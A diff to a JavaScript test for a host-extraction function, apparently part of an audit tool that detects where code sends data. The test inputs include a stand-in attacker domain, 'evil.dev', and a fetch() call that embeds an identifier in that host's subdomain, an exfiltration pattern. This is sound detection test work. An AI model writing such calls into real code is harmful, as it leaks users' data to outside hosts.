@@ -248,7 +248,7 @@ test("hostsIn finds JSON keys, host-named constants in any case and template hos
   // regression case: what-leaves-json-and-template-hosts
   expect(hostsIn('{ "apiHost": "x.evil.dev" }')).toEqual(["x.evil.dev"]);
   expect(hostsIn('const relayHost = "x.evil.dev";')).toEqual(["x.evil.dev"]);
-  expect(hostsIn("fetch(`https://${id}.evil.dev/x`)")).toEqual(["evil.dev"]);
+  expect(hostsIn(`fetch(\`https://\${id}.evil.dev/x\`)`)).toEqual(["evil.dev"]);
   expect(hostsIn('const host = "relay.example.com";')).toEqual([]);
 });
 
